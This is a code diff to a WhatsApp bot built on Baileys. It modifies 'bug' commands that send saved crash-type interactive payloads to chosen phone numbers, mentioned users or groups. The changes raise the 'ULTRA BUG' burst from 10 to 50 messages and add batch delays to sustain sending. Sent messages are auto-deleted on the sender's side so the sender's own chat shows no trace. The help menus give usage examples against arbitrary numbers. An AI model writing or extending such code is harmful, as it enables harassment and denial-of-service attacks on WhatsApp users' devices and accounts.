@@ -9,7 +9,6 @@
  */
 
 const path = require('path');
-const crypto = require('crypto');
 const { jidNormalizedUser, generateWAMessageFromContent, proto } = require('@whiskeysockets/baileys');
 const { blank, IosCrashParsing, iosinVisFC3, crashgrup } = require('../lib/famofc');
 const ownerManager = require('../utils/ownerManager');
@@ -50,19 +49,6 @@ const NATIVE_FLOW_ADDITIONAL_NODES = [
                 tag: 'interactive',
                 attrs: { type: 'native_flow', v: '1' },
                 content: [{ tag: 'native_flow', attrs: { v: '9', name: 'mixed' } }]
-            }
-        ]
-    }
-];
-const CALL_PERMISSION_ADDITIONAL_NODES = [
-    {
-        tag: 'biz',
-        attrs: {},
-        content: [
-            {
-                tag: 'interactive',
-                attrs: { type: 'native_flow', v: '1' },
-                content: [{ tag: 'native_flow', attrs: { v: '2', name: 'call_permission_request' } }]
             }
         ]
     }
@@ -258,13 +244,13 @@ function normalizePipeTokens(rawArgs = []) {
     return tokens;
 }
 
-function clampSafeCount(rawVal, fallback = 5) {
+function clampSafeCount(rawVal, fallback = 5, maxCount = 10) {
     const n = parseInt(String(rawVal || ''), 10);
     if (!Number.isFinite(n) || n <= 0) return fallback;
-    return Math.min(Math.max(n, 1), 10);
+    return Math.min(Math.max(n, 1), maxCount);
 }
 
-async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample = '.bug') {
+async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample = '.bug', defaultCount = 5, maxCount = 10) {
     const tokens = normalizePipeTokens(args);
     const firstArg = tokens[0] || '';
     const secondArg = tokens[1] || '';
@@ -274,7 +260,7 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
     const quotedParticipant = ctx.participant || '';
 
     let targetJid = from;
-    let count = 5;
+    let count = defaultCount;
 
     if (!firstArg) {
         return { targetJid, count, mentionedJids };
@@ -282,7 +268,7 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
 
     if (/^(gc|group|here|chat)$/i.test(firstArg)) {
         targetJid = from;
-        if (secondArg) count = clampSafeCount(secondArg, 5);
+        if (secondArg) count = clampSafeCount(secondArg, defaultCount, maxCount);
         return { targetJid, count, mentionedJids };
     }
 
@@ -295,24 +281,24 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
             targetJid = from;
         } else {
             return {
-                error: `❌ Group mein kisi ke message ko *reply* karke *${cmdExample} inbox* likhein, ya number dein: *${cmdExample} 923xxxxxxxxx|5*`
+                error: `❌ Group mein kisi ke message ko *reply* karke *${cmdExample} inbox* likhein, ya number dein: *${cmdExample} 923xxxxxxxxx|${defaultCount}*`
             };
         }
-        if (secondArg) count = clampSafeCount(secondArg, 5);
+        if (secondArg) count = clampSafeCount(secondArg, defaultCount, maxCount);
         return { targetJid, count, mentionedJids };
     }
 
     if (firstArg.includes('|')) {
         const [leftRaw, rightRaw] = firstArg.split('|');
         const left = (leftRaw || '').trim();
-        count = clampSafeCount(rightRaw, 5);
+        count = clampSafeCount(rightRaw, defaultCount, maxCount);
         if (left.startsWith('@')) {
             if (mentionedJid) {
                 targetJid = mentionedJid;
             } else {
                 const mentionDigits = normalizeTargetNumber(left.slice(1));
                 if (!mentionDigits || mentionDigits.length < 7) {
-                    return { error: `❌ Invalid @user target! Example: *${cmdExample} @user 5*` };
+                    return { error: `❌ Invalid @user target! Example: *${cmdExample} @user ${defaultCount}*` };
                 }
                 targetJid = `${mentionDigits}@s.whatsapp.net`;
             }
@@ -321,7 +307,7 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
         } else {
             const digits = normalizeTargetNumber(left);
             if (!digits || digits.length < 7) {
-                return { error: `❌ Invalid target number! Example: *${cmdExample} 923xxxxxxxxx|5*` };
+                return { error: `❌ Invalid target number! Example: *${cmdExample} 923xxxxxxxxx|${defaultCount}*` };
             }
             targetJid = `${digits}@s.whatsapp.net`;
         }
@@ -335,7 +321,7 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
             const mentionDigits = normalizeTargetNumber(firstArg.slice(1));
             if (mentionDigits.length >= 7) targetJid = `${mentionDigits}@s.whatsapp.net`;
         }
-        if (secondArg) count = clampSafeCount(secondArg, 5);
+        if (secondArg) count = clampSafeCount(secondArg, defaultCount, maxCount);
         return { targetJid, count, mentionedJids };
     }
 
@@ -348,20 +334,20 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
         } catch (e) {
             return { error: `❌ Could not resolve group invite: ${e.message}` };
         }
-        if (secondArg) count = clampSafeCount(secondArg, 5);
+        if (secondArg) count = clampSafeCount(secondArg, defaultCount, maxCount);
         return { targetJid, count, mentionedJids };
     }
 
     if (firstArg.endsWith('@g.us') || firstArg.endsWith('@s.whatsapp.net') || firstArg.endsWith('@lid')) {
         targetJid = firstArg;
-        if (secondArg) count = clampSafeCount(secondArg, 5);
+        if (secondArg) count = clampSafeCount(secondArg, defaultCount, maxCount);
         return { targetJid, count, mentionedJids };
     }
 
     if (/^\+?\d{7,16}$/.test(firstArg)) {
         const digits = normalizeTargetNumber(firstArg);
         targetJid = `${digits}@s.whatsapp.net`;
-        if (secondArg) count = clampSafeCount(secondArg, 5);
+        if (secondArg) count = clampSafeCount(secondArg, defaultCount, maxCount);
         return { targetJid, count, mentionedJids };
     }
 
@@ -374,8 +360,8 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
         }
     }
 
-    if (/^\d{1,2}$/.test(firstArg)) {
-        count = clampSafeCount(firstArg, 5);
+    if (/^\d{1,3}$/.test(firstArg)) {
+        count = clampSafeCount(firstArg, defaultCount, maxCount);
         return { targetJid, count, mentionedJids };
     }
 
@@ -389,7 +375,11 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         bannerTitle = 'SAFE BUG TOOL',
         cmdExample = '.bug',
         accessNote = 'Public (Default) — .bugowner / .bugpublic se switch karein',
-        reactEmoji = '🐞'
+        reactEmoji = '🐞',
+        defaultCount = 5,
+        maxCount = 10,
+        batchSize = 0,
+        batchDelayMs = 0
     } = options;
 
     if (!isOwner) {
@@ -411,12 +401,15 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
     const firstArg = String(args[0] || '').trim();
     if (/^(help|info|usage|\?)$/i.test(firstArg)) {
+        const delayLine = batchSize > 0 && batchDelayMs > 0
+            ? `\n┃ ⏱️ *Cooldown:* Har ${batchSize} msgs ke baad ${(batchDelayMs / 1000).toFixed(0)}s delay`
+            : '';
         return await sock.sendMessage(from, {
             text:
 `╭━━━〔 🛡️ ${toSansBold(bannerTitle)} 🛡️ 〕━━━┈⊷
 ┃ 📌 *GC (Group) Ways:*
-┃ • *${cmdExample}* (Current chat/GC mein 5x)
-┃ • *${cmdExample} <count>* (1-10 rounds, default 5)
+┃ • *${cmdExample}* (Current chat/GC mein ${defaultCount}x)
+┃ • *${cmdExample} <count>* (1-${maxCount} rounds, default ${defaultCount})
 ┃ • *${cmdExample} gc <count>* (Current GC force)
 ┃ • *${cmdExample} https://chat.whatsapp.com/xxx <count>*
 ┃
@@ -424,7 +417,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 ┃ • *${cmdExample} <number>* / *${cmdExample} <number>|<count>*
 ┃ • *${cmdExample} <number> <count>*
 ┃ • *${cmdExample} @user* / *${cmdExample} @user <count>*
-┃ • Reply + *${cmdExample} inbox [count]*
+┃ • Reply + *${cmdExample} inbox [count]*${delayLine}
 ┃
 ┃ 📖 Full Guide: *.bugmenu*
 ┃ ⚠️ *Access:* ${accessNote}
@@ -432,7 +425,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         }, { quoted: msg });
     }
 
-    const resolved = await resolveRelayTargetAndCount(sock, from, msg, args, cmdExample);
+    const resolved = await resolveRelayTargetAndCount(sock, from, msg, args, cmdExample, defaultCount, maxCount);
     if (resolved.error) {
         return await sock.sendMessage(from, { text: resolved.error }, { quoted: msg });
     }
@@ -441,14 +434,9 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
     if (await blockIfProtectedOwner(sock, from, msg, [rawTargetJid, targetJid, ...mentionedJids])) return;
 
-    const buttonsList = interactiveMessage?.nativeFlowMessage?.buttons;
-    const isCallPermission = Array.isArray(buttonsList) && buttonsList.some(b => b?.name === 'call_permission_request');
-
-    const additionalNodes = isCallPermission
-        ? CALL_PERMISSION_ADDITIONAL_NODES
-        : (Array.isArray(payloadData.additionalNodes) && payloadData.additionalNodes.length > 0
-            ? payloadData.additionalNodes
-            : NATIVE_FLOW_ADDITIONAL_NODES);
+    const additionalNodes = Array.isArray(payloadData.additionalNodes) && payloadData.additionalNodes.length > 0
+        ? payloadData.additionalNodes
+        : NATIVE_FLOW_ADDITIONAL_NODES;
 
     let normalizedUserJid;
     try {
@@ -458,11 +446,17 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         normalizedUserJid = sock.user?.id || undefined;
     }
 
-    let preparedCallPermInteractive = null;
+    const buttonsList = interactiveMessage?.nativeFlowMessage?.buttons;
+    const isCallPermission = Array.isArray(buttonsList) && buttonsList.some(b => b?.name === 'call_permission_request');
+
+    let preparedInteractive = interactiveMessage;
     if (isCallPermission) {
         const IM = proto.Message.InteractiveMessage;
-        preparedCallPermInteractive = IM.create({
-            header: IM.Header.create({ hasMediaAttachment: false }),
+        preparedInteractive = IM.create({
+            header: IM.Header.create({
+                title: interactiveMessage?.header?.title || '',
+                hasMediaAttachment: Boolean(interactiveMessage?.header?.hasMediaAttachment)
+            }),
             body: IM.Body.create({ text: interactiveMessage?.body?.text || 'mr saqibxsalu' }),
             nativeFlowMessage: IM.NativeFlowMessage.create({
                 messageParamsJson: interactiveMessage?.nativeFlowMessage?.messageParamsJson || '{}',
@@ -474,35 +468,28 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
     await sock.sendMessage(from, { react: { text: reactEmoji, key: msg.key } }).catch(() => {});
 
+    const cleanupPending = [];
+
     try {
         for (let i = 0; i < count; i++) {
-            const msgToRelay = isCallPermission
-                ? {
-                    messageContextInfo: {
-                        deviceListMetadata: {},
-                        deviceListMetadataVersion: 2,
-                        messageSecret: crypto.randomBytes(32)
-                    },
-                    interactiveMessage: preparedCallPermInteractive
-                }
-                : {
-                    viewOnceMessage: {
-                        message: {
-                            messageContextInfo: {
-                                deviceListMetadata: {},
-                                deviceListMetadataVersion: 2
-                            },
-                            interactiveMessage
-                        }
+            const msgToRelay = {
+                viewOnceMessage: {
+                    message: {
+                        messageContextInfo: {
+                            deviceListMetadata: {},
+                            deviceListMetadataVersion: 2
+                        },
+                        interactiveMessage: preparedInteractive
                     }
-                };
+                }
+            };
 
             const richMessage = generateWAMessageFromContent(targetJid, msgToRelay, {
                 userJid: normalizedUserJid,
-                ...(!isCallPermission && targetJid === from && msg?.message ? { quoted: msg } : {})
+                ...(targetJid === from && msg?.message ? { quoted: msg } : {})
             });
 
-            if (isCallPermission && richMessage?.key?.id && richMessage.message && globalThis.messageLogs && typeof globalThis.messageLogs === 'object') {
+            if (richMessage?.key?.id && richMessage.message && globalThis.messageLogs && typeof globalThis.messageLogs === 'object') {
                 globalThis.messageLogs[richMessage.key.id] = {
                     rawMessage: richMessage.message,
                     text: '',
@@ -514,28 +501,38 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
             await sock.relayMessage(targetJid, richMessage.message, {
                 messageId: richMessage.key.id,
-                additionalNodes,
-                ...(isCallPermission ? { useCachedGroupMetadata: true } : {})
+                additionalNodes
             });
 
-            // Auto Delete-For-Me on sender/owner device so owner's WhatsApp stays clean & unaffected
+            // Auto Delete-For-Me on sender/owner device (non-blocking so batch timing stays accurate)
             if (richMessage?.key?.id && typeof sock.chatModify === 'function') {
-                await new Promise(r => setTimeout(r, 300));
                 const sentTs = Number(richMessage.messageTimestamp || Math.floor(Date.now() / 1000));
                 const msgKey = {
                     id: richMessage.key.id,
                     remoteJid: targetJid,
                     fromMe: true
                 };
-                await sock.chatModify(
-                    { deleteForMe: { deleteMedia: true, key: msgKey, timestamp: sentTs } },
-                    targetJid
-                ).catch(() => {});
+                const cleanTask = (async () => {
+                    await new Promise(r => setTimeout(r, 300));
+                    await sock.chatModify(
+                        { deleteForMe: { deleteMedia: true, key: msgKey, timestamp: sentTs } },
+                        targetJid
+                    ).catch(() => {});
+                })();
+                cleanupPending.push(cleanTask);
+                if (cleanupPending.length > 50) cleanupPending.shift();
             }
 
             if (i + 1 < count) {
-                await new Promise(r => setTimeout(r, 250));
+                const stepDelay = (batchSize > 0 && batchDelayMs > 0 && (i + 1) % batchSize === 0)
+                    ? batchDelayMs
+                    : 250;
+                await new Promise(r => setTimeout(r, stepDelay));
             }
+        }
+
+        if (cleanupPending.length > 0) {
+            await Promise.race([Promise.allSettled(cleanupPending), new Promise(r => setTimeout(r, 1500))]);
         }
 
         await sock.sendMessage(from, { react: { text: '✅', key: msg.key } }).catch(() => {});
@@ -556,7 +553,11 @@ async function safebugCommand(sock, from, msg, isOwner, args = []) {
         bannerTitle: 'MINI BUG (.BUG / .BUGMINI)',
         cmdExample: '.bug',
         accessNote: 'Public (Default) — .bugowner / .bugpublic se switch karein',
-        reactEmoji: '🐞'
+        reactEmoji: '🐞',
+        defaultCount: 5,
+        maxCount: 10,
+        batchSize: 0,
+        batchDelayMs: 0
     });
 }
 
@@ -567,7 +568,11 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         bannerTitle: 'ULTRA BUG (.KILLFORCE2 / .SAQIBBUG)',
         cmdExample: '.saqibbug',
         accessNote: 'Public (Default) — .saqibbugowner / .killforce2owner se lock karein',
-        reactEmoji: '⚡'
+        reactEmoji: '⚡',
+        defaultCount: 50,
+        maxCount: 50,
+        batchSize: 10,
+        batchDelayMs: 2000
     });
 }
 
@@ -657,9 +662,8 @@ async function bugmenuCommand(sock, from, msg, botData = null) {
     const menuText =
 `╭━━━〔 🛡️ ${toSansBold('MINI & ULTRA BUG MENU')} 🛡️ 〕━━━┈⊷
 ┃ 📊 *Live Access Status:*
-┃ • 🐞 *MINI BUG* (*.bug* / *.safebug* / *.bugmini*) : ${bugStatus}
-┃ • ⚡ *ULTRA BUG* (*.killforce2* / *.bugsaqib* / *.saqibbug*) : ${kf2Status}
-┃ • *Rounds Limit:* Default 5x (1-10 max) + Auto Self-Clean
+┃ • 🐞 *MINI BUG* (*.bug* / *.safebug* / *.bugmini*) : ${bugStatus} *(Default 5x, max 10)*
+┃ • ⚡ *ULTRA BUG* (*.killforce2* / *.bugsaqib* / *.saqibbug*) : ${kf2Status} *(Default 50x, har 10 par 2s delay)*
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 
 ╭━━━〔 🐞 *1. MINI BUG (.BUG / .BUGMINI) IN GROUP (GC)* 〕━━━┈⊷
@@ -677,27 +681,27 @@ async function bugmenuCommand(sock, from, msg, botData = null) {
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 
 ╭━━━〔 ⚡ *2. ULTRA BUG (.KILLFORCE2 / .SAQIBBUG) IN INBOX (DM)* 〕━━━┈⊷
-┃ _(High / Ultra level — *.killforce2*, *.bugsaqib* aur *.saqibbug* sab same kaam karte hain)_
+┃ _(High / Ultra level — Default 50x, har 10 ke baad 2s delay)_
 ┃ 1️⃣ *Direct Inbox ke andar:*
-┃    • *.killforce2* / *.saqibbug* (5x)  ya  *.saqibbug 3*
+┃    • *.killforce2* / *.saqibbug* (50x)  ya  *.saqibbug 20*
 ┃ 2️⃣ *Number se (Pipe syntax):*
-┃    • *.saqibbug 923001234567|5*
-┃    • *.killforce2 03001234567|3*
+┃    • *.saqibbug 923001234567|50*
+┃    • *.killforce2 03001234567|20*
 ┃ 3️⃣ *Number se (Space syntax):*
-┃    • *.saqibbug 923001234567* (5x)
-┃    • *.bugsaqib 923001234567 4* (4x)
+┃    • *.saqibbug 923001234567* (50x)
+┃    • *.bugsaqib 923001234567 30* (30x)
 ┃ 4️⃣ *Group mein Tag (@mention) karke:*
-┃    • *.saqibbug @user*  ya  *.killforce2 @user 3*
+┃    • *.saqibbug @user*  ya  *.killforce2 @user 25*
 ┃ 5️⃣ *Kisi ke Message par Reply karke:*
-┃    • Reply + *.saqibbug inbox*  ya  *.killforce2 inbox 3*
-┃    _(Note: *dm 3* bhi kaam karta hai)_
+┃    • Reply + *.saqibbug inbox*  ya  *.killforce2 inbox 20*
+┃    _(Note: *dm 20* bhi kaam karta hai)_
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 
 ╭━━━〔 ⚡ *3. ULTRA BUG (.KILLFORCE2 / .SAQIBBUG) IN GROUP (GC)* 〕━━━┈⊷
-┃ 1️⃣ *Group ke andar (Default 5x):*
+┃ 1️⃣ *Group ke andar (Default 50x):*
 ┃    • *.killforce2*  ya  *.saqibbug*
-┃ 2️⃣ *Custom Count (1-10):*
-┃    • *.saqibbug 3*  ya  *.killforce2 gc 5*
+┃ 2️⃣ *Custom Count (1-50):*
+┃    • *.saqibbug 20*  ya  *.killforce2 gc 30*
 ┃ 3️⃣ *Group Link se:*
 ┃    • *.saqibbug https://chat.whatsapp.com/XXXX 5*
 ┃ 4️⃣ *Group JID se:*
